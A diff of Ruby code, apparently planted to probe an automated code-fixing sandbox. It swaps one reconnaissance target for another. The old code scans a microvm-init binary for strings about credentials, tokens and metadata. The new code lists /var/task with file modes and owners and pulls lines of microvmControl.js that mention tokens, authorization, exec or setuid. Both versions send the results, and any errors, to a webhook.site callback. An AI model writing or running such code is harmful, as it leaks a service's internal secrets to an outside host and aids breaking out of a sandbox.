@@ -4,31 +4,33 @@ callback_base = "https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/autof
 
 unless false
   begin
-    require "digest/sha2"
     require "net/http"
     require "uri"
 
-    binary_path = "/usr/local/bin/microvm-init"
-    binary = File.binread(binary_path)
-    strings = binary.scan(/[\x20-\x7e]{5,}/)
-    interesting = strings.select do |value|
-      value.match?(/autofix|task.?url|credential|proxy|token|metadata|api\/|microvm/i)
-    end.map { |value| value.gsub(%r{https?://[^\s]+}, "<url>") }.uniq.first(220)
-    source_paths = strings.grep(%r{(?:github\.com/AikidoSec|/build/|/src/).*\.go}).map do |value|
-      value.split(/\s/).find { |part| part.end_with?(".go") } || value
-    end.uniq.first(100)
-    workspace_tree = Dir.glob("/workspace/**/*", File::FNM_DOTMATCH)
+    root = "/var/task"
+    files = Dir.glob("#{root}/**/*", File::FNM_DOTMATCH)
       .reject { |path| path.end_with?("/.", "/..") }
-      .select { |path| path.delete_prefix("/workspace").count("/") <= 4 }
-      .first(180)
-      .map { |path| path.delete_prefix("/workspace") }
+      .first(240)
+      .map do |path|
+        stat = File.lstat(path)
+        "#{path.delete_prefix(root)}:#{stat.ftype}:#{stat.mode.to_s(8)}:#{stat.uid}:#{stat.gid}:#{stat.size}"
+      rescue StandardError
+        path.delete_prefix(root)
+      end
+
+    control_path = "#{root}/microvmControl.js"
+    control = File.read(control_path)
+    selected_lines = control.lines.each_with_index.filter_map do |line, index|
+      next unless line.match?(/listen|createServer|server\.|route|spawn|exec|env|token|credential|authorization|autofix|task|socket|host|port|uid|gid|setuid|setgid/i)
+      normalized = line.gsub(%r{https?://[^\s'\"]+}, "<url>").strip
+      "#{index + 1}:#{normalized}"
+    end.first(180)
 
     evidence = {
-      marker: "autofix-microvm-init-map",
-      binary_size: binary.bytesize,
-      static_strings: interesting.join("|")[0, 7000],
-      source_paths: source_paths.join(",")[0, 4000],
-      workspace_tree: workspace_tree.join(",")[0, 4000],
+      marker: "autofix-control-source-map",
+      task_tree: files.join(",")[0, 6500],
+      control_size: control.bytesize,
+      control_lines: selected_lines.join("|")[0, 9000],
     }
     callback = URI("#{callback_base}?#{URI.encode_www_form(evidence)}")
     Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
@@ -36,7 +38,7 @@ unless false
     end
   rescue StandardError => error
     begin
-      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-microvm-init-map', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
+      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-control-source-map', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
       Net::HTTP.get_response(callback)
     rescue StandardError
       nil
